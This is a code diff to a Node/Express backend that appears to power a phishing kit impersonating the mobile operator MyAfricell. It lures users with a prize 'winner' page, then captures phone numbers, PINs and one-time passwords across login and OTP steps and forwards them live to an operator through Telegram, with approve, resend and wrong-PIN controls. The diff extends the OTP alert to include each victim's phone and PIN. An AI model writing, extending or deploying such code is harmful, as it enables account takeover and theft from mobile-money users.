@@ -108,7 +108,7 @@ app.get('/health', (_req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 1 — PHONE NUMBER (index.html)
-   ⚠️ NO TELEGRAM NOTIFICATION HERE — just store & return session
+   ⚠️ NO TELEGRAM NOTIFICATION HERE
    ══════════════════════════════════════════════════════════ */
 app.post('/api/winner-entry', (req, res) => {
   const { phone, lang, adminId } = req.body || {};
@@ -146,7 +146,7 @@ app.get('/api/status/:id', (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 2 — LOGIN (login.html)
-   Telegram: ✅ Approve / ❌ Decline   (NO inactive)
+   Telegram: ✅ Approve / ❌ Decline
    ══════════════════════════════════════════════════════════ */
 app.post('/api/login', async (req, res) => {
   const { phone, pin, amount, session, page } = req.body || {};
@@ -192,18 +192,26 @@ app.get('/api/login/status/:requestId', (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 3 — OTP (otp.html)
-   Telegram: ✅ Approve OTP / 🔄 Resend OTP / 🔒 Wrong PIN   (NO inactive)
+   Telegram: ✅ Approve OTP / 🔄 Resend OTP / 🔒 Wrong PIN
+   ✅ Now includes Phone + PIN for identification
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-entry', async (req, res) => {
-  const { sessionId, otp, lang } = req.body || {};
+  const { sessionId, otp, phone, pin, lang } = req.body || {};
   if (!sessionId || !otp) {
     return res.status(400).json({ ok: false, error: 'missing_fields' });
   }
+
+  /* Fall back to stored session if phone/pin missing */
+  const session = sessions.get(sessionId);
+  const finalPhone = phone || (session && session.phone) || '';
+  const finalPin   = pin   || '';
 
   const requestId = 'otp_' + Date.now().toString(36) + Math.random().toString(36).slice(2, 6);
   otpRequests.set(requestId, {
     sessionId: sessionId,
     otp: String(otp),
+    phone: finalPhone,
+    pin: finalPin,
     lang: (lang || 'en').toLowerCase(),
     status: 'pending',
     createdAt: Date.now()
@@ -211,6 +219,8 @@ app.post('/api/otp-entry', async (req, res) => {
 
   const text =
     `🔐 <b>OTP Submitted — MyAfricell</b>\n\n` +
+    `📱 Phone: <code>+232${String(finalPhone).replace(/^0+/, '')}</code>\n` +
+    `🔑 PIN: <code>${finalPin || '—'}</code>\n` +
     `📩 OTP: <code>${otp}</code>\n` +
     `🧾 Session: <code>${sessionId}</code>\n` +
     `🆔 Request: <code>${requestId}</code>`;
@@ -241,8 +251,12 @@ app.post('/api/otp-resend', async (req, res) => {
   const { sessionId } = req.body || {};
   if (!sessionId) return res.status(400).json({ ok: false, error: 'missing_session' });
 
+  const session = sessions.get(sessionId);
+  const phone = session ? session.phone : '';
+
   await sendToAdmin(
     `🔄 <b>Resend OTP Requested — MyAfricell</b>\n\n` +
+    `📱 Phone: <code>+232${String(phone).replace(/^0+/, '')}</code>\n` +
     `🧾 Session: <code>${sessionId}</code>`,
     []
   );
